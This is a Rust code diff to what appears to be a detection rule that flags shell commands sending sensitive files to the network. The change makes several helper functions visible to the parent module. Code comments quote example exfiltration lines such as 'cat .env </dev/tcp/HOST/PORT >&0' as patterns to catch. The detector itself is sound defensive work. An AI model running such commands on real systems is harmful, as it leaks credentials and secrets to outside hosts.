@@ -63,7 +63,7 @@ const SUBCOMMAND_SINKS: &[(&str, &[&str])] = &[
 /// `ssh` forwards its stdin to the remote command, so it is a sink for
 /// data piped or redirected *into* it. Its own arguments are not: that
 /// is where `-i ~/.ssh/id_rsa` lives.
-const STDIN_SINK_HEADS: &[&str] = &["ssh"];
+pub(super) const STDIN_SINK_HEADS: &[&str] = &["ssh"];
 
 impl ConfigRule for SensitivePathToNetwork {
     fn id(&self) -> &str {
@@ -147,7 +147,7 @@ fn co_locates_at_top(bash: &Bash) -> bool {
 /// command in any other segment can write to it (`cat .env >&3`). Which
 /// fd ends up as the socket is not tracked (`exec {fd}<>`, `exec 4>&3`),
 /// hence the shell-wide scope.
-fn exec_opens_network(pipe: &Pipeline) -> bool {
+pub(super) fn exec_opens_network(pipe: &Pipeline) -> bool {
     pipe.redirects.iter().any(redirect_target_is_network)
         && pipe
             .commands
@@ -194,7 +194,7 @@ fn redirect_target_is_sensitive(r: &Redirect) -> bool {
 
 /// The operator does not matter: bash opens a two-way socket even for
 /// `<`, and `cat .env </dev/tcp/HOST/PORT >&0` sends through it.
-fn redirect_target_is_network(r: &Redirect) -> bool {
+pub(super) fn redirect_target_is_network(r: &Redirect) -> bool {
     r.op != RedirectOp::Heredoc && is_dev_tcp_or_udp(&r.target)
 }
 
@@ -206,7 +206,7 @@ pub(super) fn is_dev_tcp_or_udp(target: &str) -> bool {
         && bytes[8] == b'/'
 }
 
-fn invokes_network_sink(argv: &Argv) -> bool {
+pub(super) fn invokes_network_sink(argv: &Argv) -> bool {
     let argv = unwrap_all_prefix_wrappers(argv);
     let head = argv.head_basename();
     if NETWORK_SINK_HEADS.contains(&head) {
